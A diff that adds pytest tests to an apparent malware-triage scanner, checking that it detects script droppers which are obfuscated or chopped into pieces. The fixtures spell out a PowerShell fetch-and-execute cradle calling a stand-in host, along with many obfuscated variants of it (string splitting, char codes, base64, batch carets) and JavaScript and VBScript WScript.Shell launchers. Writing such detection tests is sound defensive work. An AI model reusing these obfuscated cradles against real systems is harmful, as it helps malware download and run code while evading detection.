@@ -10689,11 +10689,12 @@ def test_every_character_re_matches_to_a_letter_folds_to_it():
     """The hints are case-folded literals; `_FOLD` covers the characters
     case folding alone does not take to a bare ASCII letter. If a Python
     release adds one, this fails rather than a hint silently skipping it."""
-    for code in range(0x80, 0x110000):
-        char = chr(code)
-        for letter in "abcdefghijklmnopqrstuvwxyz":
-            if re.fullmatch(letter, char, re.IGNORECASE):
-                assert char.translate(scripts_module._FOLD).casefold() == letter, hex(code)
+    every = "".join(map(chr, range(0x80, 0x110000)))
+    found = [(letter, char) for letter in "abcdefghijklmnopqrstuvwxyz"
+             for char in re.findall(letter, every, re.IGNORECASE)]
+    assert len(found) >= 4
+    for letter, char in found:
+        assert scripts_module._casefold(char) == letter, hex(ord(char))
 
 
 def test_ordinary_text_is_cheap_to_rule_out():
@@ -16199,3 +16200,198 @@ def test_a_script_that_starts_with_its_payload_is_known_by_its_end():
     noise = random.Random(45).randbytes(400_000)
     script = b"'" + base64.b64encode(noise) + b"' | Set-Variable d\n$ErrorActionPreference = 'Stop'\n"
     assert _read_text(script, "a.ps1")[1] == {"encoded_data": "medium"}
+
+
+# v0.7.38: scripts taken apart so that no line of them says anything.
+
+from maltriage import folding as folding_module
+
+_CRADLE = "IEX (New-Object Net.WebClient).DownloadString('http://a.example/b')"
+_ENCODED = base64.b64encode(_CRADLE.encode("utf-16-le")).decode()
+_PS = "$ErrorActionPreference = 'Stop'\n$env:TEMP\n"
+_VBS = 'Dim d\nOn Error Resume Next\nSet x = CreateObject("A.B")\n'
+_RUN = "new ActiveXObject('WScript.Shell').Run('calc')"
+
+_APART_COMMANDS = {
+    "strings joined": _PS + "&('I'+'EX') (New-Object ('Net.We' + 'bClient')).('Downlo'+'adString').Invoke($u)\n",
+    "ticks": _PS + "I`E`X (New-Object Net.WebClient).\"D`ow`nloadS`tring\"($u)\n",
+    "format": _PS + "&(\"{1}{0}\"-f 'EX','I') (New-Object Net.WebClient).DownloadString($u)\n",
+    "backwards": _PS + "$x='" + _CRADLE[::-1].replace("'", "''") + "'\nIEX ($x[-1..-($x.Length)] -join '')\n",
+    "characters": _PS + "IEX (" + "+".join(f"[char]{ord(c)}" for c in _CRADLE) + ")\n",
+    "characters in hexadecimal": _PS + "IEX (" + "+".join(f"[char]0x{ord(c):x}" for c in _CRADLE) + ")\n",
+    "a list of codes": _PS + "IEX ((" + ",".join(str(ord(c)) for c in _CRADLE) + " | %{[char]$_}) -join '')\n",
+    "base64": _PS + f"$c='{_ENCODED}'\n$t=[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($c))\n"
+              ".($t.Substring(0,3)) $t\n",
+    "names": _PS + "$a='DownloadS'\n$b='tring'\n$w=New-Object Net.WebClient\nIEX $w.($a+$b).Invoke($u)\n",
+    "carets, base64": "@echo off\nsetlocal\np^o^w^e^r^s^h^e^l^l -e^n^c " + _ENCODED + "\n",
+    "batch names, base64": "@echo off\nset a=power\nset b=shell\n%a%%b% -enc " + _ENCODED + "\n",
+    "base64 of joined strings": _PS + "$c='" + base64.b64encode(
+        "&('I'+'EX') (New-Object Net.WebClient).DownloadString($u) # and so on".encode()).decode() + "'\n",
+}
+_APART_NAMES = {
+    "JavaScript strings": "var a='WScr'+'ipt.Sh'+'ell';var s=new ActiveXObject(a);function f(){}\n",
+    "JavaScript codes": "eval(String.fromCharCode(" + ",".join(str(ord(c)) for c in _RUN) + "));\n",
+    "JavaScript escapes": "eval('" + "".join(f"\\x{ord(c):02x}" for c in _RUN) + "');\n",
+    "JavaScript wide escapes": "eval('" + "".join(f"\\u{ord(c):04x}" for c in _RUN) + "');\n",
+    "VBScript codes": _VBS + "Execute " + "&".join(f"Chr({ord(c)})" for c in _RUN) + "\n",
+    "VBScript hexadecimal codes": _VBS + "Execute " + " & ".join(f"ChrW(&H{ord(c):X})" for c in _RUN) + "\n",
+    "VBScript backwards": _VBS + 'Execute StrReverse("clac nuR.)llehS.tpircSW(tcejbOetaerC")\n',
+    "VBScript, a line at a time": _VBS + 'd = "WScr"\nd = d & "ipt.Sh"\nd = d & "ell"\n',
+}
+
+
+def _text_keys(write, name, text):
+    return {f["key"]: f for f in analyse(write(name, text.encode())).findings}
+
+
+@pytest.mark.parametrize("name", sorted(_APART_COMMANDS))
+def test_a_dropper_taken_apart_is_still_one(write, name):
+    keys = _text_keys(write, "a.txt", _APART_COMMANDS[name])
+    assert keys["script_dropper"]["severity"] == "medium"
+    assert {"name": "taken_apart", "value": True} in keys["script_dropper"]["evidence"]
+    assert "script_hidden_command" not in keys      # said once
+    if name in ("backwards", "characters", "characters in hexadecimal", "a list of codes", "base64"):
+        assert _CRADLE in folding_module.fold(_APART_COMMANDS[name])
+
+
+@pytest.mark.parametrize("name", sorted(_APART_NAMES))
+def test_a_command_taken_apart_is_named(write, name):
+    finding = _text_keys(write, "a.txt", _APART_NAMES[name])["script_hidden_command"]
+    assert finding["severity"] == "medium"
+    assert finding["evidence"] == [{"name": "names", "value": ["WScript.Shell"]}]
+
+
+@pytest.mark.parametrize("text", [
+    "var s = 'a' + 'b'; var t = 'script' + '.js'; function f() {}\n",
+    "new ActiveXObject('WScript.Shell'); var x = 'a' + 'b';\n",       # in plain sight
+    "Dim d\nd = Chr(34) & \"name\" & Chr(34)\nd = d & \"x\"\n",
+    "$a = 'x' + 'y'\n$env:TEMP\n\"{0} of {1}\" -f 'a', 'b'\n",
+    "set a=b\necho %a% %PATH%\n@echo off\n",
+    "1, 2, 3, 4, 5, 6, 7, 8, 65, 66, 67, 68, 69, 70, 71, 72, 73, 74\n",
+    "x = re.compile('[^a^b^c^d]')\n", "Use `a` or `b`, and `c`d.\n"])
+def test_ordinary_string_building_says_nothing(write, text):
+    assert not {"script_dropper", "script_hidden_command"} & set(_text_keys(write, "a.txt", text))
+
+
+@pytest.mark.parametrize("text", [
+    "@echo off\nsetlocal\np^o^w^e^r^s^h^e^l^l -File a.txt\n",
+    "@echo off\nset a=power\nset b=shell\n%a%%b% -File a.txt\n"])
+def test_a_batch_command_taken_apart_is_named(write, text):
+    finding = _text_keys(write, "a.bat", text)["script_hidden_command"]
+    assert finding["evidence"][0]["value"] == ["powershell"]
+
+
+def test_what_is_in_plain_sight_too_is_not_hidden(write):
+    text = "var s=new ActiveXObject('WScript.Shell');var t='WScr'+'ipt.Shell';function f(){}\n"
+    assert "script_hidden_command" not in _text_keys(write, "a.js", text)
+    text = _PS + _CRADLE + "\n" + _APART_COMMANDS["characters"]
+    report = analyse(write("a.ps1", text.encode()))
+    assert [f["key"] for f in report.findings].count("script_dropper") == 1
+
+
+def test_a_name_given_two_values_is_not_a_constant(write):
+    once = _PS + "$a='IE'\n&($a+'X') (New-Object Net.WebClient).DownloadString($u)\n"
+    assert "script_dropper" in _text_keys(write, "a.ps1", once)
+    assert "script_dropper" not in _text_keys(write, "a.ps1", once.replace("&(", "$a='zz'\n&("))
+
+
+def test_the_language_can_be_what_was_taken_apart(write):
+    text = 'x = "CreateOb" & "ject(1) WScr" & "ipt.Shell WScr" & "ipt.Echo"\n'
+    assert analyse(write("a.txt", text.encode())).data["script"]["language"] == "vbscript"
+
+
+def test_the_folded_text_never_reaches_the_report(write):
+    report = analyse(write("a.ps1", _APART_COMMANDS["characters"].encode()))
+    assert "a.example" not in report.to_json()
+
+
+def _cut_as(style, data):
+    text = base64.b64encode(data).decode()
+    part = lambda n: [text[i:i + n] for i in range(0, len(text), n)]
+    return {
+        "array of 20": "var a=[" + ",".join(f"'{p}'" for p in part(20)) + "];var d=a.join('');\n",
+        "array of 5": "var a=[" + ", ".join(f'"{p}"' for p in part(5)) + "];\n",
+        "joined": _PS + "$d=" + "+\n    ".join(f"'{p}'" for p in part(30)) + "\n",
+        "added": _VBS + "".join(f'd = d & "{p}"\n' for p in part(40)),
+        "lines of a batch file": "@echo off\nsetlocal\n" + "".join(f"echo {p}>>%TEMP%\\a.txt\n" for p in part(40)),
+        "hexadecimal in twos": "var a=[" + ",".join(f"'{b:02x}'" for b in data) + "];\n",
+        "a letter between": "var d='" + "@".join(part(10)) + "'.replace(/@/g,'');\n",
+        "a letter replaced": _PS + "$d='" + text.replace("A", "#") + "'.Replace('#','A')\n",
+        "a letter replaced, -replace": _PS + "$d='" + text.replace("A", "#") + "' -replace '#','A'\n",
+        "a letter replaced, VBScript": _VBS + 'd="' + text.replace("A", "#") + '"\nd=Replace(d,"#","A")\n',
+        "codes": "var d=String.fromCharCode(" + ",".join(str(ord(c)) for c in text) + ");\n",
+        "characters": _PS + "$d=" + "+".join(f"[char]{ord(c)}" for c in text) + "\n",
+        "escapes": "var d='" + "".join(f"\\x{ord(c):02x}" for c in text) + "';\n",
+        "wide escapes": "var d='" + "".join(f"\\u{ord(c):04x}" for c in text) + "';\n",
+    }[style]
+
+
+_STYLES = ("array of 20", "array of 5", "joined", "added", "lines of a batch file", "hexadecimal in twos",
+           "a letter between", "a letter replaced", "a letter replaced, -replace",
+           "a letter replaced, VBScript", "codes", "characters", "escapes", "wide escapes")
+
+
+@pytest.mark.parametrize("style", _STYLES)
+def test_a_program_cut_small_is_put_together(write, style):
+    report = analyse(write("a.txt", _cut_as(style, _HELD).encode()))
+
+    def keys(r):
+        return {f["key"] for f in r.findings}.union(*map(keys, r.children)) if r.children else {
+            f["key"] for f in r.findings}
+    assert "program_as_text" in keys(report)
+
+
+@pytest.mark.parametrize("style", [s for s in _STYLES if s != "codes"])
+def test_a_program_cut_small_is_whole(style):
+    found, _, ctx = _read_text(_cut_as(style, _HELD).encode())
+    assert found["counts"]["program"] == 1
+    body = next(body for name, body in ctx["written_files"] if name.endswith(".exe"))
+    assert body[:len(_HELD) - 40] == _HELD[:len(_HELD) - 40]
+
+
+def test_random_data_cut_small_counts_only_in_what_windows_runs():
+    for script, keys in ((_cut_as("joined", _NOISE), {"encoded_data": "medium"}),
+                         (_cut_as("added", _NOISE), {"encoded_data": "medium"}),
+                         (_cut_as("array of 20", _NOISE), {})):
+        assert _read_text(script.encode())[1] == keys
+
+
+def test_words_in_a_list_are_not_a_payload():
+    words = [w.decode() for w in _quiet(40_000).split() if w.isalpha()]
+    for text in (_PS + "$w = @('" + "','".join(words) + "')\n",
+                 _PS + "$t = '" + " ".join(words) + "'.Replace(' ', '_')\n"):
+        assert not _read_text(text.encode())[1]
+
+
+def test_one_payload_is_said_once():
+    found, _, ctx = _read_text(_cut_as("joined", _HELD).encode() + _CARRIED["base64"])
+    assert found["counts"] == {"program": 1} and len(ctx["written_files"]) == 1
+    twice = _cut_as("array of 20", _HELD) + "x.replace('var','let');\n"
+    assert len(folding_module.together(twice)) == 2
+    assert _read_text(twice.encode())[0]["counts"] == {"program": 1}
+
+
+@pytest.mark.parametrize("unit", [
+    "'a'+", "'a','", "[char]65+", "Chr(65)&", "\\x41", "\\u0041", "`a", "a^", "\"{0}\"-f '", "$a='b';", "%a%",
+    "set a=b\n", "'b' + $x\n", "x = x & \"a\"\n", ".replace('a','b')", "'" + "''" * 40, "tpircsw'", "65,", "QUJD" * 8 + " ",
+    "\"" + "{1}" * 60, "fromCharCode(1,", "$a = $a + '", "&('", "http://ptth'"])
+def test_no_text_takes_long_to_fold(unit, tmp_path):
+    for lead in (_PS, "wscript '"):
+        path = tmp_path / "a.txt"
+        path.write_bytes((lead + unit * ((1 << 20) // len(unit))).encode())
+        started = time.process_time()
+        analyse(path)
+        assert time.process_time() - started < 25
+
+
+def test_odd_spaces_and_numbers_do_not_stop_the_reading():
+    for text in ("65,66\x1f,67\x1c,68,69,70,71,72,73,74", "[char]99999+[char]0xffff", "Chr(&HFFFF)",
+                 "fromCharCode(,,1x,0x,\x1f)", "\"{9}{0}\" -f 'a'", "\u0661,\u0662,3,4,5,6,7,8,9,10", "%u00zz\\777"):
+        folding_module.fold(text)
+        folding_module.together(text)
+    assert "ABCDEFGHIJ" in folding_module.fold("65,66\x1f,67\x1c,68,69,70,71,72,73,74")
+
+
+def test_folding_is_bounded():
+    text = "$a = '" + "x" * 390 + "'\n" + "$b = $a + $a\n" * 60_000
+    assert len(folding_module.fold(text)) < 8 << 20
